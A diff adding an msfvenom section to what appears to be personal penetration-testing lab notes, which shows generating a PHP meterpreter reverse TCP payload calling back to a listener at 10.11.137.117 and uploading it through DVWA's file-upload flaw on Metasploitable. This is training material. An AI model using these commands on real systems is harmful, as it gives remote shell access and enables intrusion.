@@ -255,3 +255,36 @@ Searchsploit is a command-line utility within the Metasploit Framework that enab
 To Use the Exploit in the Search list type the following command `searchsploit -m /location/of/Exploit`
 
 ***
+
+### > msfvenom
+
+Msfvenom is a versatile command-line tool in the Metasploit Framework used for generating customized payloads and shellcode. It allows security professionals to create malicious executables or scripts tailored to exploit specific vulnerabilities. Msfvenom supports various output formats and platforms, enabling the creation of payloads suitable for diverse scenarios, such as remote code execution or privilege escalation during penetration testing and ethical hacking activities.
+
+For this Demonstration, there is a file Upload Vulnerability in Metasploitable DVWA Server, we are going to create a custom payload and upload into the Server and gain meterpreter reverse tcp shell.
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/204a2736-d35b-4336-a3c8-b8335ad0acd4)
+
+This is the Section where file upload vulnerability as only the image is intended to upload as there is no input sanitization we can upload files of any format.
+
+`msfvenom -l payloads` this command will list the total available payloads.
+
+Since the Complete DVWA Website is php format, we are going to use php meterpreter reverse tcp shell, the below command will generate payload.
+
+`msfvenom -p php/meterpreter/reverse_tcp lhost=10.11.137.117 lport=9000 > exploit.php`
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/34d4ba78-f49c-4971-b2dd-3405d4b2dc7e)
+
+open `msfconsole` and use `exploit/multi/handler`
+
+open show options and set the `LHOST` and `LPORT`
+
+Set the Payload to payload/php/meterpreter/reverse_tcp by typing the command `set payload payload/php/meterpreter/reverse_tcp `
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/5c7373d9-c024-473c-a57f-df8d8f4e2524)
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/7da7335e-accf-4727-bac8-050d20fced4c)
+
+Once the handler is running navigate to File Upload Vulnerability webpage and upload the payload, once uploaded location of the payload is displayed, Copy the location and type in the url in the search column to run the exploit.
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/58e44e3f-d10c-41a8-acb6-a62ab1398e02)
+
